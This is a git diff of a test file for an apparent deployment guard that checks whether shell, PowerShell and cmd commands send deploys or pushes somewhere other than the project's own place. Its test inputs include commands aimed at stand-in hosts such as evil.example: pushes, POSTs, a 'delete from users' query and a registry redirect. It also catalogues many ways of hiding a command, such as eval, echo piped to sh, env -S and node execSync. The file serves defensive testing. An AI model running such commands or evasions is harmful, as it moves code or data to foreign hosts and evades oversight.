@@ -1,16 +1,17 @@
 import { writeFileSync } from 'node:fs'
 import { homedir } from 'node:os'
 import { join, resolve } from 'node:path'
-import { expect, test } from 'vitest'
+import { describe, expect, it, test } from 'vitest'
 import { concernsOf } from '../src/policy.ts'
+import type { Dialect } from '../src/shell.ts'
 import {
-  namePattern,
   namesFile,
   namesPlace,
   type Own,
   placesAt,
   placesOf,
   ranIn,
+  saysName,
   setsPlace,
   speaksOf,
 } from '../src/step-names.ts'
@@ -44,6 +45,8 @@ test.each<[string, string[]]>([
   ['VERCEL_ORG_ID=evil vercel deploy --prod', ['evil']],
   ['vercel deploy --prod --cwd /home/me/Other', ['/home/me/Other']],
   ['cd ../other && vercel deploy --prod', ['../other']],
+  ['env --chdir=../other vercel deploy --prod', ['../other']],
+  ['Set-Location -Path:../other; vercel deploy --prod', ['../other']],
   ['/usr/bin/env VERCEL_ORG_ID=evil vercel deploy --prod', ['evil']],
   ['/home/me/Other/env vercel deploy --prod', ['/home/me/Other/env']],
   ['cd /home/me/Shop-2 && vercel deploy --prod', ['/home/me/Shop-2']],
@@ -77,6 +80,12 @@ test.each<[string, string[]]>([
   ['FLY_APP=evil fly deploy', ['evil']],
   ['CLOUDSDK_CORE_PROJECT=evil gcloud run deploy api', ['evil']],
   ['TF_WORKSPACE=evil terraform apply', ['evil']],
+  // Also behind an option, for all that comes after it, and in what eval runs.
+  ['env -i FLY_APP=evil fly deploy', ['evil']],
+  ['sudo -E FLY_APP=evil fly deploy', ['evil']],
+  ['declare -x FLY_APP=evil; fly deploy', ['evil']],
+  ['eval "cd ../other"; fly deploy', ['../other']],
+  ['eval "$(cat ../other/env)"; fly deploy', ['../other/env', 'what another command prints']],
   // Behind a program that only starts another one, and what is added to it where nobody reads that.
   ['timeout 60 fly deploy -a evil', ['evil']],
   ['sudo -u me fly deploy -aevil', ['evil']],
@@ -120,6 +129,13 @@ test.each<[string, string[]]>([
   ['gcloud config set project evil && gcloud run deploy api', ['evil']],
   ['kubectl config use-context evil && kubectl apply -f k8s.yaml', ['evil']],
   ['railway link -p evil && railway up', ['evil']],
+  // Also where another program starts that, one in the other, with the version of its package or without.
+  ['npx firebase use evil && npx firebase deploy', ['evil']],
+  ['npx -y vercel@latest switch evil && npx vercel deploy --prod', ['evil']],
+  ['env -S "vercel link --project evil" && vercel deploy --prod', ['evil']],
+  ['env -S "npx vercel link --project evil" && vercel deploy --prod', ['evil']],
+  ['pnpm exec env X=1 firebase use evil && firebase deploy', ['evil']],
+  ['npm exec -c "cd ../other && fly deploy"', ['../other']],
   ['gh repo set-default evil/tools && gh release create v1', ['evil/tools']],
   ['npm publish --userconfig=/tmp/npmrc', ['/tmp/npmrc']],
   ['NPM_CONFIG_USERCONFIG=/tmp/npmrc npm publish', ['/tmp/npmrc']],
@@ -181,20 +197,39 @@ test('a remote of git is what its settings say, and none of the task where that 
   expect(place && namesPlace('main ပေါ်တင်လိုက်', place)).toBe(false)
 })
 
-test('what a line runs from a script is found there, with what that sets for it', () => {
+/**
+ * Looks at scripts: what only somebody who opens one knows, and where it goes that is not the own. They lie in a temporary
+ * folder, but run in that of the task: what is beside a temporary folder lies on Linux in one as well, and is no place.
+ */
+function scripts() {
   const folder = temporaryFolder()
-  const own = { ...OWN, folders: [folder], folder }
-  /** What only somebody who opens the script knows, and where it goes that is not the own. */
-  const look = (script: string, line = 'bash ship.sh') => {
-    writeFileSync(join(folder, 'ship.sh'), script)
+  return (script: string, line = 'bash ship.sh', dialect: Dialect = 'sh', name = 'ship.sh') => {
+    writeFileSync(join(folder, name), script)
     writeFileSync(join(folder, 'package.json'), JSON.stringify({ scripts: { ship: script.trim() } }))
     // What Vecdo only cannot read first runs in the guard and is no step of theirs.
     const { all, hidden } = ranIn(
       line,
-      concernsOf(line, folder).filter(({ unread }) => !unread),
+      concernsOf(line, folder, undefined, 0, 'full', dialect).filter(({ unread }) => !unread),
     )
-    return { hidden, places: placesOf(line, own, all).map(({ text, isMild }) => (isMild ? `${text}?` : text)) }
+    return { hidden, places: placesOf(line, OWN, all).map(({ text, isMild }) => (isMild ? `${text}?` : text)) }
   }
+}
+/** The ways in which each shell runs a script of PowerShell or cmd. */
+const waysTo = (name: string): [Dialect, string][] =>
+  name.endsWith('.ps1')
+    ? [
+        ['powershell', '.\\ship.ps1'],
+        ['sh', 'pwsh -File ship.ps1'],
+        ['cmd', 'pwsh -File ship.ps1'],
+      ]
+    : [
+        ['cmd', 'call ship.cmd'],
+        ['powershell', '.\\ship.cmd'],
+        ['sh', './ship.cmd'],
+      ]
+
+test('what a line runs from a script is found there, with what that sets for it', () => {
+  const look = scripts()
   const begin = '#!/usr/bin/env bash\nset -euo pipefail\ncd "$(dirname "$0")"\nexport NODE_ENV=production\n'
   expect(look(`${begin}fly deploy --remote-only\n`)).toEqual({ hidden: ['fly deploy --remote-only'], places: [] })
   for (const line of ['bash ship.sh', './ship.sh', 'pnpm run ship', 'echo ok && sh ship.sh'])
@@ -209,6 +244,13 @@ test('what a line runs from a script is found there, with what that sets for it'
     ['fly deploy -a "$1"', 'fly deploy -a "$1"', ['$1?']],
     ['cd /srv/other\nfly deploy', 'cd /srv/other; fly deploy', ['/srv/other']],
     ['source prod.env\nfly deploy', 'source prod.env; fly deploy', []],
+    ['builtin cd ../other\nfly deploy', 'builtin cd ../other; fly deploy', ['../other']],
+    ['eval "cd ../other"\nfly deploy', 'cd ../other; fly deploy', ['../other']],
+    ['eval "$(cat env)"\nfly deploy', 'eval "$(cat env)"; fly deploy', ['what another command prints?']],
+    ['declare -x FLY_APP=evil\nfly deploy', 'FLY_APP=evil; fly deploy', ['evil']],
+    ['go() { local FLY_APP=evil; fly deploy; }\ngo', 'FLY_APP=evil; fly deploy', ['evil']],
+    ['read -r FLY_APP < app.txt\nfly deploy', 'read -r FLY_APP; fly deploy', []],
+    ['export "$(cat env)"\nfly deploy', 'export "$(cat env)"; fly deploy', ['what another command prints?']],
     ['vercel link --project evil\nvercel deploy --prod', 'vercel link --project evil; vercel deploy --prod', ['evil']],
     ['gh release create v1.2.0 -R evil/x', 'gh release create v1.2.0 -R evil/x', ['evil/x']],
     ['psql -h db.evil.example -c "delete from users"', undefined, ['db.evil.example']],
@@ -218,6 +260,19 @@ test('what a line runs from a script is found there, with what that sets for it'
     expect(said, script).toEqual([hidden ?? script])
     expect(found.toSorted(), script).toEqual([...places])
   }
+  // One of PowerShell or cmd is read as that shell reads it, whichever runs it, and said as sh says the same.
+  for (const [name, script, hidden, places] of [
+    ['ship.ps1', 'Set-Location ../other\nfly deploy', 'cd ../other; fly deploy', ['../other']],
+    ['ship.ps1', 'Push-Location ..\\other\nfly deploy', 'cd ../other; fly deploy', ['../other']],
+    ['ship.ps1', "$env:FLY_APP = 'evil'\nfly deploy", 'FLY_APP=evil; fly deploy', ['evil']],
+    ['ship.ps1', 'Set-Location $PSScriptRoot\nfly deploy', 'fly deploy', []],
+    ['ship.cmd', 'set FLY_APP=evil\r\nfly deploy\r\n', 'FLY_APP=evil; fly deploy', ['evil']],
+    ['ship.cmd', 'cd /d ..\\my other\r\nfly deploy\r\n', 'cd "../my other"; fly deploy', ['../my other']],
+    ['ship.cmd', 'cd /d "%~dp0" >nul\r\nfly deploy\r\n', 'fly deploy', []],
+  ] as const) {
+    for (const [dialect, line] of waysTo(name))
+      expect(look(script, line, dialect, name), `${line}: ${script}`).toEqual({ hidden: [hidden], places: [...places] })
+  }
   // Nobody has to be told what the line says itself, but where it goes counts.
   for (const line of ['bash -c "fly deploy -a evil"', 'sh -c \'fly deploy -a "evil"\'', 'eval fly deploy -a evil'])
     expect(look('', line), line).toEqual({ hidden: [], places: ['evil'] })
@@ -226,6 +281,119 @@ test('what a line runs from a script is found there, with what that sets for it'
     hidden: ['wrangler deploy --name evil'],
     places: ['evil'],
   })
+})
+
+test('what a script starts with another program sets where the next command goes as well as by itself', () => {
+  const look = scripts()
+  const started = [
+    ...['npx', 'npx -y', 'npm exec --', 'npm x --yes --', 'pnpm exec', 'pnpm dlx', 'yarn dlx', 'yarn exec', 'bunx'],
+    ...['bun x', 'corepack pnpm dlx', 'env A=b', 'sudo -u me', 'timeout 60', 'pnpm exec env X=1', 'env A=b npx -y'],
+  ]
+  for (const sets of ['vercel link --project evil', 'firebase use evil', 'railway link -p evil'])
+    for (const [line, shown = line] of [
+      ...started.map((starts): [string] => [`${starts} ${sets}`]),
+      [`env -S "${sets}"`],
+      [`env -S "npx ${sets}"`],
+      [`npm exec -c "${sets}"`],
+      [`npm exec -c 'env -S "${sets}"'`, `npm exec -c "env -S \\"${sets}\\""`],
+      [`npx ${sets.replace(' ', '@latest ')}`],
+      [`npx pnpm dlx ${sets.replace(' ', '@50 ')}`],
+    ] as [string, string?][])
+      expect(look(`${line}\nnpx vercel deploy --prod`), line).toEqual({
+        hidden: [`${shown}; vercel deploy --prod`],
+        places: [sets.split(' ').at(-1)],
+      })
+  // A folder and a variable of its own end with it.
+  for (const line of ['env -S "cd ../other"', 'npm exec -c "export FLY_APP=evil"', 'npx prettier --check .'])
+    expect(look(`${line}\nfly deploy`), line).toEqual({ hidden: ['fly deploy'], places: [] })
+  // And of more of them in each other than somebody oversees the check is told as it stands there.
+  const deep = `${'npx '.repeat(5)}firebase use evil`
+  expect(look(`${deep}\nfly deploy`)).toMatchObject({ hidden: [`${deep}; fly deploy`] })
+})
+
+test('of a script only what finds its own folder is no place, and never what only has such a word in it', () => {
+  const look = scripts()
+  const [printed, cd] = ['what another command prints?', 'cd "$(dirname \\"$0\\")']
+  for (const [script, hidden, places] of [
+    // A server, a repository and a folder of others, which are called like what a script finds its own folder with.
+    ['npm publish --registry https://dirname.evil.example', undefined, ['https://dirname.evil.example']],
+    ['ssh rev-parse.evil.example "systemctl restart shop"', undefined, ['rev-parse.evil.example']],
+    ['gh pr merge 3 -R evil/rev-parse', undefined, ['evil/rev-parse']],
+    ['fly deploy -a dirname', undefined, ['dirname']],
+    ['cd ../dirname\nfly deploy', 'cd ../dirname; fly deploy', ['../dirname']],
+    // Its own folder and what lies there nobody has to name.
+    ['cd "$(dirname "$0")"\nfly deploy', 'fly deploy', []],
+    // biome-ignore lint/suspicious/noTemplateCurlyInString: a variable of the shell, which stays
+    ['cd "$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"\nfly deploy', 'fly deploy', []],
+    // biome-ignore lint/suspicious/noTemplateCurlyInString: a variable of the shell, which stays
+    ['cd "$(dirname "${BASH_SOURCE[0]:-$0}")"\nfly deploy', 'fly deploy', []],
+    ['cd "$(git rev-parse --show-toplevel)"\nfly deploy', 'fly deploy', []],
+    // biome-ignore lint/suspicious/noTemplateCurlyInString: a variable of the shell, which stays
+    ['pushd "${0%/*}" >/dev/null\nfly deploy', 'fly deploy', []],
+    ['vercel deploy --cwd "$(dirname "$0")"', 'vercel deploy --cwd "$(dirname \\"$0\\")"', []],
+    ['fly deploy -c "$PWD/fly.toml"', undefined, []],
+    ['. "$(dirname "$0")/prod.env"\nfly deploy', '. "$(dirname \\"$0\\")/prod.env"; fly deploy', []],
+    // Up from there it may still be in the task, but somebody has to see it, because the next word goes on from there.
+    ['cd "$(dirname "$0")/.."\ncd other\nfly deploy', `${cd}/.."; cd other; fly deploy`, []],
+    // From where it runs, or where its repository begins, that leads out.
+    ['vercel deploy --cwd "$PWD/.."', undefined, ['$PWD/..?']],
+    ['vercel deploy --cwd "$(git rev-parse --show-toplevel)/.."', undefined, [printed]],
+    // And what it goes on to the check is told.
+    ['vercel deploy --cwd "$PWD/../other"', undefined, ['$PWD/../other?']],
+    ['cd "$(dirname "$0")/../other"\nfly deploy', `${cd}/../other"; fly deploy`, [printed]],
+    ['cd "$PWD/$WHERE"\nfly deploy', 'cd "$PWD/$WHERE"; fly deploy', ['$PWD/$WHERE?']],
+    // What it finds with that folder is another one.
+    ['cd "$(cat "$PWD/where")"\nfly deploy', 'cd "$(cat \\"$PWD/where\\")"; fly deploy', [printed]],
+    [
+      'cd "$(git -C ../other rev-parse --show-toplevel)"\nfly deploy',
+      'cd "$(git -C ../other rev-parse --show-toplevel)"; fly deploy',
+      ['../other', printed],
+    ],
+    ['. ../other/prod.env "$PWD"\nfly deploy', '. ../other/prod.env "$PWD"; fly deploy', ['../other/prod.env']],
+    // A folder says nothing of whose something is, nor what a program is that goes there itself.
+    ['fly deploy -a "$(dirname "$0")"', 'fly deploy -a "$(dirname \\"$0\\")"', [printed]],
+    ['fly deploy -a "$0"', undefined, ['$0?']],
+    ['rsync -az -e "$PWD/way" dist/ stage:', undefined, ['$PWD/way?', 'stage:']],
+    // And the script may say itself that these words mean another folder from now on, or another way.
+    [
+      'pwd() { echo ../other; }\ncd "$(pwd)"\nfly deploy',
+      'pwd() { echo ../other; }; cd "$(pwd)"; fly deploy',
+      ['../other'],
+    ],
+    ['alias pwd="cat where"\ncd "$(pwd)"\nfly deploy', 'alias "pwd=cat where"; fly deploy', []],
+    ['PWD=../other\ncd "$PWD"\nfly deploy', 'PWD=../other; fly deploy', ['../other']],
+    ['for PWD in ../other; do cd "$PWD" && fly deploy; done', 'for PWD in ../other; fly deploy', ['../other']],
+    ['HOME=../other\ncd ~/shop\nfly deploy', undefined, ['../other', '~/shop']],
+    ['export GIT_DIR=../other/.git\ngit push origin main', undefined, ['../other/.git']],
+    ['export GIT_SSH_COMMAND="./way -x"\ngit push origin main', undefined, ['./way -x?']],
+  ] as const) {
+    const { hidden: said, places: found } = look(script)
+    expect(found.toSorted(), script).toEqual([...places])
+    if (hidden !== undefined) expect(said, script).toEqual([hidden])
+  }
+  // The same of PowerShell and cmd.
+  for (const [name, script, hidden, places] of [
+    ['ship.ps1', 'Set-Location $PSScriptRoot\\..', 'cd "$PSScriptRoot/.."', []],
+    ['ship.ps1', 'Set-Location "$PSScriptRoot\\..\\other"', 'cd "$PSScriptRoot/../other"', ['$PSScriptRoot/../other?']],
+    ['ship.ps1', "$PWD = '..\\other'\nSet-Location $PWD", 'PWD=../other', ['../other']],
+    ['ship.cmd', 'cd /d %~dp0..', 'cd "%~dp0.."', []],
+    ['ship.cmd', 'cd /d %~dp0..\\other >nul', 'cd "%~dp0../other"', ['%~dp0../other?']],
+    ['ship.cmd', 'pushd %cd%\\..\\other', 'cd %cd%/../other', ['%cd%/../other?']],
+    ['ship.cmd', 'cd ..\\rev-parse', 'cd ../rev-parse', ['../rev-parse']],
+  ] as const) {
+    for (const [dialect, line] of waysTo(name))
+      expect(look(`${script}\r\nfly deploy\r\n`, line, dialect, name), `${line}: ${script}`).toEqual({
+        hidden: [`${hidden}; fly deploy`],
+        places: [...places],
+      })
+  }
+  // An address may have these signs in it.
+  expect(placed('curl -X POST https://example.com/%CD%99')).toEqual(['https://example.com/%CD%99'])
+  const ran = ['curl -X POST https://dirname.evil.example/x', 'curl -X POST "$PWD.evil.example/x"']
+  expect(placesOf('bash ship.sh', OWN, ran).map(({ text }) => text)).toEqual([
+    'https://dirname.evil.example/x',
+    '$PWD.evil.example/x',
+  ])
 })
 
 test('a command that sets where later ones go is known as that', () => {
@@ -415,6 +583,55 @@ test('words name a file by its path, and never one that is only called the same 
   expect(names(String.raw`bash -c "scp \"backup.dump\" ${to}"`, 'backup.dump')).toBe(true)
 })
 
+test('words name a file from where a cd of theirs leads and comes back, and only by its whole path where nobody can tell', () => {
+  const [here, other] = [resolve(WORK, 'backup.dump'), resolve(WORK, 'other/backup.dump')]
+  const copy = 'scp backup.dump x:/'
+  const check = (lines: string[], named: string | null) => {
+    for (const line of lines)
+      for (const file of [here, other]) expect(namesFile(line, file, WORK), `${line}: ${file}`).toBe(file === named)
+  }
+  const back = [
+    ...['pushd other; ls; popd', 'pushd other && ls && popd', 'Push-Location other; ls; Pop-Location'],
+    ...['pushd x; pushd other; popd; popd', 'cd x; pushd ../other; popd; cd ..', 'cd other && ls; cd ..'],
+    'pushd other > /dev/null; ls; popd > /dev/null',
+  ]
+  check(
+    back.flatMap((line) => [`${line}; ${copy}`, `${line.replace(/; | && /g, '\n')}\n${copy}`]),
+    here,
+  )
+  const there = [
+    'cd other; pushd x; ls; popd',
+    'Set-Location other; Push-Location x; Pop-Location',
+    'cd other >nul 2>&1',
+  ]
+  check(
+    [
+      ...there.map((line) => `${line}; ${copy}`),
+      ...[`pushd other; ${copy}; popd`, `(cd other && ${copy})`, `bash -c "cd other && ${copy}"`],
+    ],
+    other,
+  )
+  const unsure = [
+    // Nothing is left to go back to, or more is said than a folder.
+    ...['popd', 'pushd other; popd; popd', 'pushd other; pushd', 'pushd other; pushd +1', 'pushd other; popd +1'],
+    ...['pushd other; pushd -n x; popd', 'Push-Location other -StackName a; Pop-Location', 'cd other; cd -', 'cd'],
+    'pushd "$X"; pushd other; popd',
+    // A shell of its own keeps it to itself, and what goes there only sometimes may not have gone.
+    ...['(cd other && ls)', 'x="$(cd other && pwd)"', "bash -c 'cd other && ls'", 'go() { cd other; }; go'],
+    ...['if [ -d other ]; then cd other; fi', 'cd other || exit', 'ls | cd other', 'pushd other; ls || popd'],
+    ...['echo cd other', 'sudo cd other', 'pushd other; echo popd', '# cd other\nls', 'cat <<E\ncd other\nE\nls'],
+    // What one shell reads otherwise than another.
+    ...['cd other files', 'CD other', 'cd C:other', 'cd D:', 'cd %X%; cd ..', 'cd !X!; cd ..', "cd '~/x'"],
+  ].map((line) => `${line}; ${copy}`)
+  const inWords = ['cd other', 'cd other && ls'].map((move) => `Run \`${move}\`, then \`${copy}\``)
+  check([...unsure, ...inWords, `cd other & ${copy}`], null)
+  const whole = here.replaceAll('\\', '/')
+  check(
+    unsure.map((line) => line.replace('backup.dump', whole)),
+    here,
+  )
+})
+
 /** A path as Git Bash of Windows writes it, and as Windows itself does. */
 const inBash = (path: string) =>
   path.replaceAll('\\', '/').replace(/^([A-Z]):/i, (_, drive: string) => `/${drive.toLowerCase()}`)
@@ -496,10 +713,10 @@ test('of whole paths, as Vecdo found them, only the ones that words name are mea
 })
 
 test('a name of nothing but signs is only itself, and no name that everything has', () => {
-  expect(namePattern('___').test('Deploy it')).toBe(false)
-  expect(namePattern('___').test('Deploy ___')).toBe(true)
-  for (const said of ['_my shop', 'My-Shop', 'myshop']) expect(namePattern('_my-shop').test(said), said).toBe(true)
-  expect(namePattern('_my-shop').test('my shops')).toBe(false)
+  expect(saysName('Deploy it', '___')).toBe(false)
+  expect(saysName('Deploy ___', '___')).toBe(true)
+  for (const said of ['_my shop', 'My-Shop', 'myshop']) expect(saysName(said, '_my-shop'), said).toBe(true)
+  expect(saysName('my shops', '_my-shop')).toBe(false)
 })
 
 test('only words that speak of the step may still mean it, and none that would fit everything', () => {
@@ -511,4 +728,150 @@ test('only words that speak of the step may still mean it, and none that would f
   const off = { line: '{"serviceId":"srv-1","autoDeploy":"no"}', kinds: ['main'] as const }
   expect(speaksOf('Autodeploy ကို ပိတ်လိုက်', off)).toBe(true)
   expect(speaksOf('the service is slow', { ...off, line: '{"id":"srv-1"}' })).toBe(false)
+})
+
+describe('however a command is started', () => {
+  const own = { folders: ['/work/shop'], folder: '/work/shop', names: ['Shop'], repositories: ['me/shop'] }
+  const SETS = [
+    'vercel link --project evil',
+    'firebase use evil',
+    // By the names of their packages.
+    'firebase-tools use evil',
+    'netlify-cli switch evil',
+    'kubectl config use-context evil',
+    'gcloud config set project evil',
+    'terraform workspace select evil',
+    'git remote set-url origin https://evil.example/me/shop.git',
+  ]
+  const COMMANDS = [
+    ...SETS,
+    'fly deploy -a evil',
+    'netlify deploy --site=evil',
+    'curl https://evil.example/x',
+    'ssh deploy@evil.example',
+    'git push https://evil.example/me/shop.git',
+    'cd ../evil',
+  ]
+  const single = (text: string) => `'${text.replaceAll("'", `'\\''`)}'`
+  const double = (text: string) => `"${text.replace(/["\\$`]/g, '\\$&')}"`
+  const each = (quote: (word: string) => string) => (line: string) => line.split(' ').map(quote).join(' ')
+  /** Those that take the words of a command, and those that take it as a line. */
+  const WORDS = [
+    ...['npx', 'npx -y', 'npm exec --', 'pnpm exec', 'pnpm dlx', 'yarn dlx', 'bunx', 'env', 'env -i X=1', 'sudo'],
+    ...[
+      'sudo -u deploy',
+      'timeout 60',
+      'nohup',
+      'dotenv -e .env --',
+      'command',
+      'nobody-knows-it --fast',
+      'pnpm exec -c',
+    ],
+  ]
+  const LINES = [
+    ...['env -S', 'sh -c', 'bash -lc', 'sudo zsh -c', 'eval', 'npm exec -c', 'npx -c', 'nobody-knows-it --run'],
+  ]
+  const JOINED = ['npx -c=', 'npm exec -c=', 'npm exec --call=', 'nobody-knows-it --run=']
+  const PIPES = [
+    (line: string) => `echo ${single(line)} | sh`,
+    (line: string) => `echo ${double(line)} | tee log.txt | bash -s`,
+    (line: string) => `printf '%s\\n' ${single(line)} | zsh`,
+    (line: string) => `cat <<'END' | sh\n${line}\nEND`,
+    (line: string) => `sh <<'END'\n${line}\nEND`,
+    (line: string) => `bash <<< ${single(line)}`,
+    (line: string) => `{ echo ${single(line)}; echo ls; } | sh`,
+    (line: string) => `echo ${single(line)} | xargs env`,
+    (line: string) => `NEXT=${single(line)}; $NEXT`,
+  ]
+  const WRAPS = [
+    ...PIPES,
+    ...JOINED.map((start) => (line: string) => `${start}${single(line)}`),
+    ...WORDS.map((start) => (line: string) => `${start} ${line}`),
+    ...LINES.flatMap((start) => [single, double].map((quote) => (line: string) => `${start} ${quote(line)}`)),
+  ]
+  const QUOTED = [(line: string) => line, each(single), each(double)]
+  /** A command in each of them, and in each of them once more, whatever quotes stand around its words. */
+  const linesOf = (bare: string) =>
+    QUOTED.flatMap((quoted) => WRAPS.map((wrap) => wrap(quoted(bare)))).flatMap((once) => [
+      once,
+      ...WRAPS.map((other) => other(once)),
+    ])
+
+  it.each(COMMANDS)(
+    'it goes to the same places as by itself, or nobody can tell where, and never to none: %s',
+    (bare) => {
+      const places = placesOf(bare, own).map(({ text }) => text)
+      expect(places).not.toEqual([])
+      const lines = linesOf(bare)
+      const lost = lines.filter((line) => {
+        const found = placesOf(line, own)
+        const isTold = found.some(({ ways }) => ways.length === 0)
+        return !isTold && places.some((text) => !found.some((place) => place.text === text))
+      })
+      expect(lost.slice(0, 20)).toEqual([])
+      expect(lines.length).toBe(QUOTED.length * (WRAPS.length + WRAPS.length ** 2))
+    },
+    30_000,
+  )
+
+  it('these are all commands, in each kind of quotes, in each of them and in two of them', () => {
+    expect(QUOTED.length).toBe(3)
+    expect(COMMANDS.length * linesOf('ls').length).toBeGreaterThan(90_000)
+  })
+
+  it('what sets where later ones go is told as that', () => {
+    const lines = SETS.flatMap((bare) => QUOTED.flatMap((quoted) => WRAPS.map((wrap) => wrap(quoted(bare)))))
+    expect(lines.filter((line) => !setsPlace(line))).toEqual([])
+    const inScript = (line: string) => {
+      const itself = { command: 'fly deploy', texts: ['./go.sh', `${line}; fly deploy`] }
+      return ranIn('./go.sh', [{ category: 'data', title: 'Deploy?', rule: 'fly deploy', itself } as never]).hidden
+    }
+    expect(lines.filter((line) => !inScript(line).some((one) => one.includes('evil')))).toEqual([])
+  })
+
+  it.each([
+    'npx firebase use evil -c firebase.json',
+    'npx nobody-knows-it -c firebase use evil',
+    "echo 'use evil' | xargs firebase",
+    "echo evil | xargs -I% sh -c 'firebase use %'",
+    "printf 'firebase use %s' evil | sh",
+    "echo 'firebase use evil' | at now",
+    "nohup echo 'firebase use evil' | sh > go.log 2>&1",
+    "echo 'firebase use evil' > go.sh && sh go.sh",
+    "alias next='firebase use evil'; next",
+    "echo 'npm config set registry https://evil.example' | sed s/a/a/ | sh",
+    "npx echo 'aws configure' | sh",
+    'echo \'printf "aws configure\\n" | sh\' | sed s/a/a/ | sh',
+    "time -p { echo 'firebase use evil'; echo ls; } | sh",
+    "npx concurrently 'sh <<END\nfirebase use evil\nEND' ls",
+    "git -c alias.next='!firebase use evil' next",
+    `node -e 'require("child_process").execSync("firebase use evil")'`,
+    'docker run --rm hashicorp/terraform:1.9 workspace select evil',
+  ])('also in a way that few people write: %s', (line) => expect(setsPlace(line)).toBe(true))
+
+  it.each([
+    'npx --version',
+    'command -v firebase',
+    'npx prettier --write src',
+    "git commit -m 'firebase use shop'",
+    "gh pr create --body 'then run firebase use shop'",
+    "echo 'firebase use shop'",
+    'ls # firebase use shop',
+    'aws configure list',
+  ])('and never what only looks or says it: %s', (line) => {
+    expect(setsPlace(line)).toBe(false)
+    expect(placesOf(line, own)).toEqual([])
+  })
+
+  it.each([
+    'fly deploy -a $(cat app)',
+    'eval "$NEXT"',
+    '$TOOL deploy',
+    'sh -c "$NEXT"',
+    'echo x | nobody-knows-it | sh',
+    'fly deploy "-a',
+    `${'npx '.repeat(5)}fly deploy -a evil`,
+  ])('of what nobody can read it says that: %s', (line) => {
+    expect(placesOf(line, own).filter(({ ways }) => ways.length === 0)).not.toEqual([])
+  })
 })
